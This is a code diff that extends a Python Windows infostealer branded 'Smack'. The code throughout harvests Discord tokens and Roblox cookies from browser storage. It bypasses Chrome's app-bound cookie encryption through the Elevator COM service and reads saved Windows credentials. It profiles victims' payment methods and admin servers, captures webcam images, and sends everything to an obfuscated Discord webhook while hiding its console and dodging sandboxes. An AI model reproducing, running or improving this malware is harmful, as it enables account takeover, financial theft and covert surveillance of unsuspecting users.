@@ -1,16 +1,44 @@
-# ---------------------------------------------------------------- config
-HIDE_CONSOLE = True
-DEBUG = False
-START_JITTER = True
-BUDGET = 40
+# ------------------------------------------------------------------ imports
+import base64
+import ctypes
+import glob
+import os
+import re
+import sys
+import tempfile
+import threading
+import time
+import urllib.error
+import urllib.request
+from concurrent.futures import ThreadPoolExecutor
+from ctypes import wintypes
 
-CAM_DEVICE = 1
+from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+
+# ------------------------------------------------------------------ config
+HIDE_CONSOLE = True
+DEBUG = False            # print() as well as log to file
+LOG_FILE = True          # append to %TEMP%\smk.log
+FORCE_RUN = False        # True = ignore the analyst/sandbox bail
+START_JITTER = True
+
+BUDGET = 40              # seconds before collection stops
+
+CAM_DEVICE = 1           # 1 = first enumerable device
 CAM_DELAY_MS = 500
 CAM_COLOR = 5793266
 CAM_BOUNDARY = "----SmackBoundaryQ7xL2vP9"
 
-DESC_BUDGET = 3800
-MAX_WORKERS = 16
+MAX_GUILD_LIST = 120
+MAX_GUILD_FETCH = 40
+DESC_BUDGET = 2600       # embed 1 (identity)
+GUILD_BUDGET = 2600      # embed 2 (guilds)
+CAM_BUDGET = 2600        # embed 2 (cookies / camera caption)
+MAX_WORKERS = 8
+SPOOL_MAX = 400
+
+# Leave empty to use the built-in encoded webhook.
+WEBHOOK = ""
 
 MUTEX_NAME = b"Local\\{6B1E4C2A-9D77-4F03-A5E8-2C4D91F0B7A6}"
 
@@ -18,7 +46,10 @@ ERROR_ALREADY_EXISTS = 183
 SW_HIDE = 0
 CRED_TYPE_GENERIC = 1
 COMPUTER_NAME_DNS_HOSTNAME = 1
-READ_LIMIT = 64 * 1024 * 1024
+READ_LIMIT = 96 * 1024 * 1024
+
+CLSCTX_INPROC_SERVER = 1
+COINIT_APARTMENTTHREADED = 2
 
 S_ROBLOX = "Roblox"
 S_LSTORAGE = "LocalStorage"
@@ -63,9 +94,19 @@ TOKEN_RE = re.compile(
 )
 MARKER_RE = re.compile(rb"dQw4w9WgXcQ:([A-Za-z0-9+/=]{25,})")
 
-# ---------------------------------------------------------------- state
+ELEVATOR_CLSID = {
+    "chrome": "{708860E0-F641-4611-8895-7D867DD3675B}",
+    "chrome_sxs": "{708860E0-F641-4611-8895-7D867DD3675B}",
+    "edge": "{1FCBE96C-1697-43AF-9140-14B89E5EA315}",
+    "brave": "{576B31AF-6369-4E6B-8560-E2772A0B33DD}",
+}
+ELEVATOR_IID = "{463ABECF-410D-407F-8AF5-0DF35A005CC8}"
+
+# ------------------------------------------------------------------ state
 START = time.time()
 SPOOL = os.path.join(tempfile.gettempdir(), "smk.spool")
+LOG_PATH = os.path.join(tempfile.gettempdir(), "smk.log")
+_log_lock = threading.Lock()
 
 
 def late():
@@ -75,7 +116,7 @@ def late():
 def sp_add(tok, plat):
     try:
         with open(SPOOL, "a", encoding="utf-8") as f:
-            f.write("%s\x1f%s\n" % (plat, tok))
+            f.write("%s\x1f%s\n" % (tok, plat))
     except OSError:
         pass
 
@@ -95,25 +136,43 @@ def sp_pending():
     except OSError:
         done = set()
     out = []
+    seen = set()
     try:
         with open(SPOOL, encoding="utf-8") as f:
             for l in f:
                 l = l.rstrip("\n")
                 if not l:
                     continue
-                p, _, t = l.partition("\x1f")
-                if t and t not in done and (t, p) not in out:
+                t, _, p = l.partition("\x1f")
+                if t and t not in done and (t, p) not in seen:
+                    seen.add((t, p))
                     out.append((t, p))
     except OSError:
         pass
     return out
 
 
-# ---------------------------------------------------------------- win32
+def sp_compact():
+    """Drop completed entries and bound the spool."""
+    pend = sp_pending()
+    if len(pend) > SPOOL_MAX:
+        pend = pend[-SPOOL_MAX:]
+    try:
+        with open(SPOOL, "w", encoding="utf-8") as f:
+            for t, p in pend:
+                f.write("%s\x1f%s\n" % (t, p))
+        with open(SPOOL + ".d", "w", encoding="utf-8") as f:
+            pass
+    except OSError:
+        pass
+
+
+# ------------------------------------------------------------------ win32
 kernel32 = ctypes.WinDLL("kernel32", use_last_error=True)
 user32 = ctypes.WinDLL("user32", use_last_error=True)
 crypt32 = ctypes.WinDLL("crypt32", use_last_error=True)
 advapi32 = ctypes.WinDLL("advapi32", use_last_error=True)
+ole32 = ctypes.WinDLL("ole32", use_last_error=True)
 
 kernel32.CreateMutexA.argtypes = [ctypes.c_void_p, wintypes.BOOL, wintypes.LPCSTR]
 kernel32.CreateMutexA.restype = wintypes.HANDLE
@@ -130,6 +189,13 @@ kernel32.GetComputerNameA.argtypes = [wintypes.LPSTR,
 kernel32.GetConsoleWindow.restype = wintypes.HWND
 user32.ShowWindow.argtypes = [wintypes.HWND, ctypes.c_int]
 
+ole32.CLSIDFromString.argtypes = [wintypes.LPCWSTR, ctypes.c_void_p]
+ole32.CoCreateInstance.argtypes = [ctypes.c_void_p, ctypes.c_void_p,
+                                   wintypes.DWORD, ctypes.c_void_p,
+                                   ctypes.POINTER(ctypes.c_void_p)]
+ole32.CoTaskMemFree.argtypes = [ctypes.c_void_p]
+ole32.CoInitializeEx.argtypes = [ctypes.c_void_p, wintypes.DWORD]
+
 
 class DATA_BLOB(ctypes.Structure):
     _fields_ = [("cbData", wintypes.DWORD),
@@ -141,6 +207,11 @@ crypt32.CryptUnprotectData.argtypes = [
     ctypes.POINTER(DATA_BLOB), ctypes.c_void_p, ctypes.c_void_p,
     wintypes.DWORD, ctypes.POINTER(DATA_BLOB)]
 crypt32.CryptUnprotectData.restype = wintypes.BOOL
+
+
+class GUID(ctypes.Structure):
+    _fields_ = [("Data1", wintypes.DWORD), ("Data2", wintypes.WORD),
+                ("Data3", wintypes.WORD), ("Data4", ctypes.c_ubyte * 8)]
 
 
 class FILETIME(ctypes.Structure):
@@ -173,15 +244,23 @@ advapi32.CredFree.argtypes = [ctypes.c_void_p]
 
 
 def log(msg):
-    if not DEBUG:
+    if not (DEBUG or LOG_FILE):
         return
-    try:
-        print(msg)
-    except Exception:
-        pass
+    if DEBUG:
+        try:
+            print(msg)
+        except Exception:
+            pass
+    if LOG_FILE:
+        with _log_lock:
+            try:
+                with open(LOG_PATH, "a", encoding="utf-8") as f:
+                    f.write("%s %s\n" % (time.strftime("%H:%M:%S"), msg))
+            except OSError:
+                pass
 
 
-# ---------------------------------------------------------------- webhook
+# ------------------------------------------------------------------ webhook
 _WH_ENC = bytes([
     0x72, 0x1D, 0x6F, 0x57, 0xF6, 0x8F, 0xFE, 0xD8, 0xCD, 0x2B, 0x08, 0x6D, 0x52, 0xEF,
     0xD2, 0xB7, 0x95, 0x7A, 0x5E, 0x3F, 0x18, 0xFA, 0xD3, 0xBA, 0x87, 0x64, 0x44, 0x27,
@@ -198,6 +277,8 @@ _wh_cache = None
 
 def wh():
     global _wh_cache
+    if WEBHOOK:
+        return WEBHOOK[WEBHOOK.find("/api/"):]
     if _wh_cache is not None:
         return _wh_cache
     buf = bytearray(_WH_ENC)
@@ -207,7 +288,19 @@ def wh():
     return _wh_cache
 
 
-# ---------------------------------------------------------------- json
+def post_embeds(embeds):
+    """embeds: list of already-serialised JSON object fragments."""
+    if not embeds:
+        return 0
+    payload = '{"username":"Smack","embeds":[%s]}' % ",".join(embeds)
+    status, _ = http_req("discord.com", wh(), body=payload.encode("utf-8"),
+                         ctype="application/json")
+    if status not in (200, 204):
+        log("webhook post failed: %s" % status)
+    return status
+
+
+# ------------------------------------------------------------------ json
 def esc(s):
     if not s:
         s = "None"
@@ -231,6 +324,7 @@ def esc(s):
 
 
 def esc_budget(s, budget):
+    """Escape into a fixed byte budget. Returns (text, overflowed)."""
     if not s:
         s = "None"
     o = []
@@ -255,6 +349,15 @@ def esc_budget(s, budget):
         o.append(t)
         budget -= n
     return "".join(o), False
+
+
+def embed(title, desc, color):
+    """Serialise one embed, truncating the description to a safe budget."""
+    body, over = esc_budget(desc, DESC_BUDGET)
+    if over:
+        body += "\\n...(truncated)"
+    return ('{"title":"%s","description":"%s","color":%d}'
+            % (esc(title), body, color))
 
 
 def _skip_ws(j, p):
@@ -303,6 +406,7 @@ def jstr(j, key):
 
 
 def jnum(j, key):
+    """Returns (found, value)."""
     if not j:
         return False, 0
     i = j.find(key)
@@ -324,6 +428,8 @@ def jbool(j, key):
     if i < 0:
         return -1
     p = _skip_ws(j, i + len(key))
+    if p >= len(j):
+        return -1
     if j[p:p + 4] == b"true":
         return 1
     if j[p:p + 5] == b"false":
@@ -331,14 +437,12 @@ def jbool(j, key):
     return -1
 
 
-# ---------------------------------------------------------------- fs / crypto
-def read_file(path):
+# ------------------------------------------------------------------ fs / crypto
+def read_file(path, limit=READ_LIMIT):
+    """Read the head of a file. Never raises, never buffers past `limit`."""
     try:
-        size = os.path.getsize(path)
-        if size <= 0 or size > READ_LIMIT:
-            return None
         with open(path, "rb") as f:
-            return f.read()
+            return f.read(limit)
     except OSError:
         return None
 
@@ -346,6 +450,7 @@ def read_file(path):
 def dpapi(data):
     if not data:
         return None
+    # src must outlive the call: DATA_BLOB only stores a raw pointer
     src = ctypes.create_string_buffer(data, len(data))
     blob_in = DATA_BLOB(len(data), ctypes.cast(src, ctypes.POINTER(ctypes.c_ubyte)))
     blob_out = DATA_BLOB()
@@ -376,7 +481,175 @@ def tc(c):
     return c in TOKEN_CHARS
 
 
-# ---------------------------------------------------------------- http
+# ------------------------------------------------------------------ app-bound encryption
+_exe_cache = {}
+_abe_dead = set()
+_abe_lock = threading.Lock()
+
+
+def exe_candidates(browser):
+    if browser in _exe_cache:
+        return _exe_cache[browser]
+    rel = {
+        "chrome": ["\\Google\\Chrome\\Application\\chrome.exe"],
+        "chrome_sxs": ["\\Google\\Chrome SxS\\Application\\chrome.exe"],
+        "edge": ["\\Microsoft\\Edge\\Application\\msedge.exe"],
+        "brave": ["\\BraveSoftware\\Brave-Browser\\Application\\brave.exe"],
+    }.get(browser, [])
+    roots = [os.environ.get("PROGRAMFILES"), os.environ.get("PROGRAMFILES(X86)"),
+             os.environ.get("LOCALAPPDATA")]
+    found = []
+    for r in roots:
+        if not r:
+            continue
+        for s in rel:
+            p = r + s
+            if os.path.isfile(p):
+                found.append(p)
+    _exe_cache[browser] = found
+    return found
+
+
+def abe_decrypt(browser, blob):
+    """Chrome 127+ App-Bound Encryption via the Elevator COM service.
+
+    Returns the DPAPI blob the service hands back, or None.
+    """
+    clsid_s = ELEVATOR_CLSID.get(browser)
+    if not clsid_s or not blob:
+        return None
+    if browser in _abe_dead:
+        return None
+    exes = exe_candidates(browser)
+    if not exes:
+        return None
+
+    clsid = GUID()
+    iid = GUID()
+    if ole32.CLSIDFromString(clsid_s, ctypes.byref(clsid)) != 0:
+        return None
+    if ole32.CLSIDFromString(ELEVATOR_IID, ctypes.byref(iid)) != 0:
+        return None
+
+    ptr = ctypes.c_void_p()
+    hr = ole32.CoCreateInstance(ctypes.byref(clsid), None, CLSCTX_INPROC_SERVER,
+                                ctypes.byref(iid), ctypes.byref(ptr))
+    if hr != 0 or not ptr:
+        log("abe %s: CoCreateInstance 0x%08X" % (browser, hr & 0xFFFFFFFF))
+        with _abe_lock:
+            _abe_dead.add(browser)
+        return None
+
+    vtbl = None
+    try:
+        vtbl = ctypes.cast(ptr, ctypes.POINTER(ctypes.POINTER(ctypes.c_void_p)))[0]
+        proto = ctypes.WINFUNCTYPE(wintypes.HRESULT, ctypes.c_void_p,
+                                   wintypes.LPCWSTR, ctypes.c_void_p,
+                                   wintypes.DWORD,
+                                   ctypes.POINTER(ctypes.c_void_p),
+                                   ctypes.POINTER(wintypes.DWORD))
+        decrypt = proto(vtbl[5])
+        buf = ctypes.create_string_buffer(blob, len(blob))
+        for exe in exes:
+            out = ctypes.c_void_p()
+            out_len = wintypes.DWORD(0)
+            hr = decrypt(ptr, exe, ctypes.cast(buf, ctypes.c_void_p), len(blob),
+                         ctypes.byref(out), ctypes.byref(out_len))
+            if hr == 0 and out and out_len.value:
+                try:
+                    return ctypes.string_at(out, out_len.value)
+                finally:
+                    ole32.CoTaskMemFree(out)
+            if out:
+                ole32.CoTaskMemFree(out)
+            log("abe %s: DecryptData 0x%08X" % (browser, hr & 0xFFFFFFFF))
+        return None
+    except Exception as exc:
+        log("abe %s: %r" % (browser, exc))
+        return None
+    finally:
+        if vtbl is not None:
+            try:
+                ctypes.WINFUNCTYPE(wintypes.ULONG, ctypes.c_void_p)(vtbl[2])(ptr)
+            except Exception:
+                pass
+
+
+def app_bound_key(data, browser):
+    p = data.find(S_QABEK)
+    if p < 0:
+        return None
+    p = data.find(b":", p)
+    if p < 0:
+        return None
+    p = data.find(b'"', p)
+    if p < 0:
+        return None
+    p += 1
+    e = data.find(b'"', p)
+    if e < 0 or e <= p:
+        return None
+
+    raw = b64d(data[p:e])
+    if not raw or len(raw) <= 12 or not raw.startswith(S_APPB):
+        return None
+    blob = raw[4:]
+
+    inner = abe_decrypt(browser, blob) if browser else None
+    if inner:
+        for off in range(min(8, len(inner))):
+            t = dpapi(inner[off:])
+            if t and len(t) == 32:
+                return t
+        if len(inner) == 32:
+            return inner
+
+    # blind fallback for builds where the service is unreachable
+    for off in range(2):
+        if len(blob) <= off + 8:
+            continue
+        t = dpapi(blob[off:])
+        if t and len(t) >= 32:
+            return t[-32:]
+    return None
+
+
+def load_key(ls_path, browser=None):
+    data = read_file(ls_path)
+    if not data:
+        return None
+
+    p = data.find(S_QEK)
+    if p >= 0:
+        p = data.find(b":", p)
+        if p >= 0:
+            p = data.find(b'"', p)
+            if p >= 0:
+                p += 1
+                e = data.find(b'"', p)
+                if e > p:
+                    raw = b64d(data[p:e])
+                    if raw and len(raw) > 5 and raw.startswith(S_DPAPI):
+                        t = dpapi(raw[5:])
+                        if t and len(t) == 32:
+                            return t
+    return app_bound_key(data, browser)
+
+
+def key_for(directory, is_profile, browser):
+    key = load_key(os.path.join(directory, S_LOCALSTATE), browser)
+    if key:
+        return key
+    if is_profile:
+        parent = os.path.dirname(directory)
+        if parent:
+            key = load_key(os.path.join(parent, S_LOCALSTATE), browser)
+            if key:
+                return key
+    return None
+
+
+# ------------------------------------------------------------------ http
 _tls = threading.local()
 
 
@@ -416,34 +689,46 @@ def http_req(host, path, auth=None, body=None, ctype=None):
 def http_auth(path, token):
     status, body = http_req("discord.com", path, auth=token)
     tries = 0
-    while status == 429 and tries < (2 if late() else 3):
-        ra = getattr(_tls, "ra", 0)
-        wait = ra * 1000 if ra else (1000 << tries)
-        wait = min(wait, 2500 if late() else 8000)
-        time.sleep(wait / 1000.0)
+    while status in (429, 500, 502, 503, 504) and tries < (2 if late() else 3):
+        if status == 429:
+            ra = getattr(_tls, "ra", 0)
+            wait = ra * 1000 if ra else (1000 << tries)
+        else:
+            wait = 500 << tries
+        time.sleep(min(wait, 2500 if late() else 8000) / 1000.0)
         tries += 1
         status, body = http_req("discord.com", path, auth=token)
     return status, body
 
 
 _g_ip = None
+_ip_fail_at = 0.0
 _ip_lock = threading.Lock()
 
 
 def get_ip():
-    global _g_ip
+    global _g_ip, _ip_fail_at
     if _g_ip is not None:
         return _g_ip
     with _ip_lock:
         if _g_ip is not None:
             return _g_ip
-        status, body = http_req("api.ipify.org", "/")
-        if status == 200 and body:
-            _g_ip = body.split(b"\n")[0].split(b"\r")[0].decode("utf-8", "replace")
-    return _g_ip
+        if _ip_fail_at and time.time() - _ip_fail_at < 60:
+            return None
+        for host, path in (("api.ipify.org", "/"), ("ifconfig.me", "/ip"),
+                           ("icanhazip.com", "/")):
+            status, body = http_req(host, path)
+            if status == 200 and body:
+                _g_ip = body.split(b"\n")[0].split(b"\r")[0].decode(
+                    "utf-8", "replace").strip()
+                if _g_ip:
+                    return _g_ip
+                _g_ip = None
+        _ip_fail_at = time.time()
+    return None
 
 
-# ---------------------------------------------------------------- roblox
+# ------------------------------------------------------------------ roblox
 def add_cookie(out, s):
     n = len(s)
     l = 0
@@ -514,27 +799,21 @@ def send_roblox(cookies):
     host = os.environ.get("COMPUTERNAME") or "?"
     user = os.environ.get("USERNAME") or "?"
 
-    d = ("```yaml\nPC Name: %s\nUsername: %s\nIP: %s\nSource: "
-         "%%LOCALAPPDATA%%\\%s\\%s\\%s\n```" % (host, user, ip,
-                                                S_ROBLOX, S_LSTORAGE, S_RCD))
-    for line in bytes(cookies).split(b"\n"):
-        if line:
-            d += "\n```\n%s\n```" % line.decode("utf-8", "replace")
+    head = ("```yaml\nPC Name: %s\nUsername: %s\nIP: %s\nSource: "
+            "%%LOCALAPPDATA%%\\%s\\%s\\%s\n```" % (host, user, ip,
+                                                   S_ROBLOX, S_LSTORAGE, S_RCD))
 
-    title = esc("Roblox cookie: " + esc(host))
+    lines = [l.decode("utf-8", "replace")
+             for l in bytes(cookies).split(b"\n") if l]
+    body = "```\n%s\n```" % "\n```\n```\n".join(lines)
 
-    desc, over = esc_budget(d, DESC_BUDGET)
-    if over:
-        desc += "\\n...(truncated)"
-
-    payload = ('{"embeds":[{"title":"%s","description":"%s",'
-               '"color":14043963}],"username":"Smack"}' % (title, desc))
-
-    http_req("discord.com", wh(), body=payload.encode("utf-8"),
-             ctype="application/json")
+    post_embeds([
+        embed("Roblox cookie: " + host, head, 14043963),
+        embed("Roblox cookies: " + host, body, 14043963),
+    ])
 
 
-# ---------------------------------------------------------------- credentials
+# ------------------------------------------------------------------ credentials
 def grab_saved_accounts(out):
     count = wintypes.DWORD(0)
     creds = ctypes.POINTER(PCREDENTIALW)()
@@ -575,84 +854,25 @@ def grab_saved_accounts(out):
         advapi32.CredFree(creds)
 
 
-# ---------------------------------------------------------------- scanning
-def scan_plain(data, out, platform):
+# ------------------------------------------------------------------ scanning
+def scan_plain(data, out, platform, skip=None):
     if b"." not in data:
         return
-    p = platform.encode() + b"\n"
+    tail = platform.encode() + b"\n"
     for m in TOKEN_RE.finditer(data):
-        out += m.group()
-        out += b"\x1f"
-        out += p
-
-
-def app_bound_key(data):
-    p = data.find(S_QABEK)
-    if p < 0:
-        return None
-    p = data.find(b":", p)
-    if p < 0:
-        return None
-    p = data.find(b'"', p)
-    if p < 0:
-        return None
-    p += 1
-    e = data.find(b'"', p)
-    if e < 0 or e <= p:
-        return None
-
-    raw = b64d(data[p:e])
-    if not raw or len(raw) <= 12 or not raw.startswith(S_APPB):
-        return None
-
-    blob = raw[4:]
-    for off in range(2):
-        if len(blob) <= off + 8:
+        g = m.group()
+        if skip and g in skip:
             continue
-        t = dpapi(blob[off:])
-        if t and len(t) >= 32:
-            return t[-32:]
-    return None
+        if skip is not None:
+            skip.add(g)
+        out += g
+        out += b"\x1f"
+        out += tail
 
 
-def load_key(ls_path):
-    data = read_file(ls_path)
-    if not data:
-        return None
-
-    p = data.find(S_QEK)
-    if p >= 0:
-        p = data.find(b":", p)
-        if p >= 0:
-            p = data.find(b'"', p)
-            if p >= 0:
-                p += 1
-                e = data.find(b'"', p)
-                if e > p:
-                    raw = b64d(data[p:e])
-                    if raw and len(raw) > 5 and raw.startswith(S_DPAPI):
-                        t = dpapi(raw[5:])
-                        if t and len(t) == 32:
-                            return t
-    return app_bound_key(data)
-
-
-def key_for(directory, is_profile):
-    key = load_key(os.path.join(directory, S_LOCALSTATE))
-    if key:
-        return key
-    if is_profile:
-        parent = os.path.dirname(directory)
-        if parent:
-            key = load_key(os.path.join(parent, S_LOCALSTATE))
-            if key:
-                return key
-    return None
-
-
-def scan_tokens(directory, platform, is_profile, out):
+def scan_tokens(directory, platform, is_profile, out, browser=None):
     ldb = os.path.join(directory, S_LS_SP, S_LEVELDB)
-    key = key_for(directory, is_profile)
+    key = key_for(directory, is_profile, browser)
     plat = platform.encode()
 
     files = []
@@ -671,6 +891,7 @@ def scan_tokens(directory, platform, is_profile, out):
         if not data or len(data) < 64:
             continue
 
+        found = set()
         if key:
             for m in MARKER_RE.finditer(data):
                 raw = b64d(m.group(1))
@@ -686,12 +907,16 @@ def scan_tokens(directory, platform, is_profile, out):
                 while vl < cl and pt[vl] in TOKEN_CHARS:
                     vl += 1
                 if vl >= 30:
-                    out += pt[:vl]
+                    tok = pt[:vl]
+                    if tok in found:
+                        continue
+                    found.add(tok)
+                    out += tok
                     out += b"\x1f"
                     out += plat
                     out += b"\n"
 
-        scan_plain(data, out, platform)
+        scan_plain(data, out, platform, found)
 
 
 def scan_firefox(prof, out):
@@ -708,7 +933,7 @@ def scan_firefox(prof, out):
         scan_plain(data, out, "Firefox")
 
 
-# ---------------------------------------------------------------- time
+# ------------------------------------------------------------------ time
 def parse_iso(s):
     try:
         return time.strptime(s[:19], "%Y-%m-%dT%H:%M:%S")
@@ -717,11 +942,42 @@ def parse_iso(s):
 
 
 def fmt_st(st):
-    return "%02d/%02d/%04d at %02d:%02d:%02d" % (
+    return "%02d/%02d/%04d at %02d:%02d:%02d UTC" % (
         st.tm_mday, st.tm_mon, st.tm_year, st.tm_hour, st.tm_min, st.tm_sec)
 
 
-# ---------------------------------------------------------------- per token
+# ------------------------------------------------------------------ guilds
+def guild_span(a, state, infos):
+    gid = jstr(a, b'"id":')
+    nm = jstr(a, b'"name":')
+    hasp, perm = jnum(a, b'"permissions":')
+    hasm, mc = jnum(a, b'"approximate_member_count":')
+    state["count"] += 1
+
+    if not (hasp and gid and nm and ((perm & 8) or (perm & 32))):
+        return
+    state["adm"] += 1
+    if state["shown"] >= MAX_GUILD_LIST:
+        return
+    state["shown"] += 1
+
+    extra = ""
+    if state["fetched"] < MAX_GUILD_FETCH and not late():
+        state["fetched"] += 1
+        _, body = http_auth("/api/v10/guilds/%s" % gid.decode(), state["token"])
+        if body:
+            van = jstr(body, b'"vanity_url_code":')
+            if van and van != b"null":
+                extra = "; .gg/%s" % van.decode("utf-8", "replace")
+
+    name = nm.decode("utf-8", "replace")
+    if hasm:
+        infos.append("\nㅤ- [%s]: %d%s" % (name, mc, extra))
+    else:
+        infos.append("\nㅤ- [%s]: ?%s" % (name, extra))
+
+
+# ------------------------------------------------------------------ per token
 seen_tok = set()
 seen_id = set()
 seen_cand = set()
@@ -732,17 +988,18 @@ def process_token(candidate, platform):
     token = candidate
     status, body = http_auth("/api/v10/users/@me", token)
 
-    k = 1
-    while k <= 2 and status == 401:
-        if len(token) < 70:
-            break
-        trimmed = token[k:]
-        status, body = http_auth("/api/v10/users/@me", trimmed)
-        if status == 200:
-            token = trimmed
-        k += 1
+    if status == 401 and len(token) >= 70:
+        for k in (1, 2):
+            trimmed = token[k:]
+            status, body = http_auth("/api/v10/users/@me", trimmed)
+            if status == 200:
+                token = trimmed
+                break
+            if status != 401:
+                break
 
     if status != 200 or not body:
+        log("token rejected: %s %s" % (status, platform))
         return False
 
     un = jstr(body, b'"username":')
@@ -760,10 +1017,25 @@ def process_token(candidate, platform):
     uid_s = uid.decode("utf-8", "replace")
     with seen_lock:
         if uid_s in seen_id or token in seen_tok:
+            log("duplicate: %s" % uid_s)
             return False
         seen_id.add(uid_s)
         seen_tok.add(token)
 
+    # ---- identity + token (embed 1)
+    vs = "True" if ver == 1 else "False" if ver == 0 else "None"
+    ms = "True" if mfa == 1 else "False" if mfa == 0 else "None"
+
+    d = ("```yaml\nToken Location: %s\nUser ID: %s\nEmail: %s\n"
+         "Phone Number: %s\nMFA Enabled: %s\nFlags: %d\nLocale: %s\n"
+         "Verified: %s\n```||`%s`||" % (
+             platform, uid_s,
+             em.decode("utf-8", "replace") if em else "None",
+             ph.decode("utf-8", "replace") if ph else "None",
+             ms, flags,
+             loc.decode("utf-8", "replace") if loc else "None", vs, token))
+
+    # ---- nitro
     nitro = False
     exp = ""
     if not late():
@@ -776,37 +1048,134 @@ def process_token(candidate, platform):
                 if st:
                     exp = fmt_st(st)
 
-    ip = get_ip() or "None"
-    vs = "True" if ver == 1 else "False" if ver == 0 else "None"
-    ms = "True" if mfa == 1 else "False" if mfa == 0 else "None"
-
-    d = ("```yaml\nUser ID: %s\nEmail: %s\nPhone Number: %s\n"
-         "MFA Enabled: %s\nFlags: %d\nLocale: %s\nVerified: %s\n```" % (
-             uid_s,
-             em.decode("utf-8", "replace") if em else "None",
-             ph.decode("utf-8", "replace") if ph else "None",
-             ms, flags,
-             loc.decode("utf-8", "replace") if loc else "None", vs))
+    avail = 0
+    blist = []
+    if not late():
+        _, bs = http_auth("/api/v10/users/@me/guilds/premium/subscription-slots",
+                          token)
+        if bs:
+            now = time.mktime(time.gmtime())
+            p = 0
+            while True:
+                p = bs.find(b'"cooldown_ends_at":', p)
+                if p < 0:
+                    break
+                p += 19
+                while p < len(bs) and bs[p] in b' "':
+                    p += 1
+                iso = bytearray()
+                while p < len(bs) and bs[p] not in b'",}' and len(iso) < 39:
+                    iso.append(bs[p])
+                    p += 1
+                iso = iso.decode("utf-8", "replace")
+                if iso.startswith("null"):
+                    blist.append("ㅤ- Available now\n")
+                    avail += 1
+                    continue
+                st = parse_iso(iso)
+                if st and time.mktime(st) <= now:
+                    blist.append("ㅤ- Available now\n")
+                    avail += 1
+                elif st:
+                    blist.append("ㅤ- Available on %s\n" % fmt_st(st))
 
     if nitro:
-        d += "\nNitro Informations:\n```yaml\nHas Nitro: True\nExpiration Date: %s\n```" % (exp or "None")
+        d += ("\nNitro Informations:\n```yaml\nHas Nitro: True\n"
+              "Expiration Date: %s\nBoosts Available: %d\n%s```" % (
+                  exp or "None", avail, "".join(blist)))
+    elif avail:
+        d += ("\nNitro Informations:\n```yaml\nBoosts Available: %d\n%s```"
+              % (avail, "".join(blist)))
 
-    d += ("```yaml\nIP: %s\nUsername: %s\nPC Name: %s\nToken Location: %s\n"
-          "```Token:\n ||`%s`||" % (
-              ip, os.environ.get("USERNAME") or "?",
-              os.environ.get("COMPUTERNAME") or "?", platform, token))
+    # ---- payment methods
+    pm = 0
+    valid = 0
+    types = []
+    if not late():
+        _, pay = http_auth("/api/v10/users/@me/billing/payment-sources", token)
+        if pay:
+            p = 0
+            while True:
+                p = pay.find(b'"type":', p)
+                if p < 0:
+                    break
+                found, t = jnum(pay[p:], b'"type":')
+                if not found:
+                    p += 7
+                    continue
+                nx = pay.find(b'"type":', p + 7)
+                seg = pay[p:] if nx < 0 else pay[p:nx]
+                bad = jstr(seg, b'"invalid":') == b"true"
+                if t == 1:
+                    types.append("CreditCard ")
+                    pm += 1
+                    if not bad:
+                        valid += 1
+                elif t == 2:
+                    types.append("PayPal ")
+                    pm += 1
+                    if not bad:
+                        valid += 1
+                p += 7
 
-    title = esc("Discord user data: " + esc(un.decode("utf-8", "replace")))
-    desc, over = esc_budget(d, DESC_BUDGET)
-    if over:
-        desc += "\\n...(truncated)"
+    if pm:
+        d += ("\nPayment Methods:\n```yaml\nAmount: %d\nValid Methods: %d "
+              "method(s)\nType: %s\n```" % (pm, valid, "".join(types)))
 
-    payload = ('{"embeds":[{"title":"%s","description":"%s",'
-               '"color":3092790}],"username":"Smack"}' % (title, desc))
+    d += ("\n```yaml\nIP: %s\nUsername: %s\nPC Name: %s\n```" % (
+        get_ip() or "None", os.environ.get("USERNAME") or "?",
+        os.environ.get("COMPUTERNAME") or "?"))
 
-    http_req("discord.com", wh(), body=payload.encode("utf-8"),
-             ctype="application/json")
-    sp_done(token)
+    embeds = [embed("Discord user data: " + un.decode("utf-8", "replace"),
+                    d, 3092790)]
+
+    # ---- guilds (embed 2, own budget, cannot truncate the token)
+    state = {"count": 0, "adm": 0, "shown": 0, "fetched": 0, "token": token}
+    infos = []
+    _, gbody = http_auth("/api/v10/users/@me/guilds?with_counts=true", token)
+    if gbody:
+        depth = 0
+        ins = False
+        esc_ = False
+        ob = None
+        for i, ch in enumerate(gbody):
+            if ins:
+                if esc_:
+                    esc_ = False
+                elif ch == 0x5C:
+                    esc_ = True
+                elif ch == 0x22:
+                    ins = False
+                continue
+            if ch == 0x22:
+                ins = True
+            elif ch == 0x7B:
+                depth += 1
+                if depth == 1:
+                    ob = i
+            elif ch == 0x7D:
+                if depth == 1 and ob is not None:
+                    guild_span(gbody[ob:], state, infos)
+                if depth:
+                    depth -= 1
+
+    gcount = state["count"]
+    if not infos:
+        infos.append("No admin guilds" if gcount else "No guilds")
+    elif state["adm"] > state["shown"]:
+        infos.append("\nㅤ- (+%d more)" % (state["adm"] - state["shown"]))
+
+    gl = "```yaml\nGuilds: %d\nAdmin Permissions: %s\n```" % (
+        gcount, "".join(infos))
+    gbody_txt, gover = esc_budget(gl, GUILD_BUDGET)
+    if gover:
+        gbody_txt += "\\n...(truncated)"
+    embeds.append('{"title":"%s","description":"%s","color":3092790}'
+                  % (esc("Guilds: " + un.decode("utf-8", "replace")),
+                     gbody_txt))
+
+    post_embeds(embeds)
+    sp_done(candidate)
     return True
 
 
@@ -818,7 +1187,7 @@ def safe_process_token(tok, plat):
         return False
 
 
-# ---------------------------------------------------------------- webcam
+# ------------------------------------------------------------------ webcam
 def json_escape(s):
     o = []
     for ch in s:
@@ -843,8 +1212,41 @@ def cam_hostname():
     return "unknown-host"
 
 
+def cam_upload(data, fname, mime):
+    host = json_escape(cam_hostname())
+    ts = time.strftime("%Y-%m-%dT%H:%M:%S.000Z", time.gmtime())
+
+    payload = ('{"username":"Smack",'
+               '"attachments":[{"id":0,"filename":"%s"}],'
+               '"embeds":[{"title":"%s","color":%d,"timestamp":"%s",'
+               '"image":{"url":"attachment://%s"},'
+               '"footer":{"text":"Camera"}}]}' % (fname, host, CAM_COLOR, ts,
+                                                  fname))
+
+    body = bytearray()
+    body += ("--%s\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n"
+             "Content-Type: application/json\r\n\r\n%s\r\n" % (
+                 CAM_BOUNDARY, payload)).encode("utf-8")
+    body += ("--%s\r\nContent-Disposition: form-data; name=\"files[0]\"; "
+             "filename=\"%s\"\r\nContent-Type: %s\r\n\r\n" % (
+                 CAM_BOUNDARY, fname, mime)).encode("utf-8")
+    body += data
+    body += ("\r\n--%s--\r\n" % CAM_BOUNDARY).encode("utf-8")
+
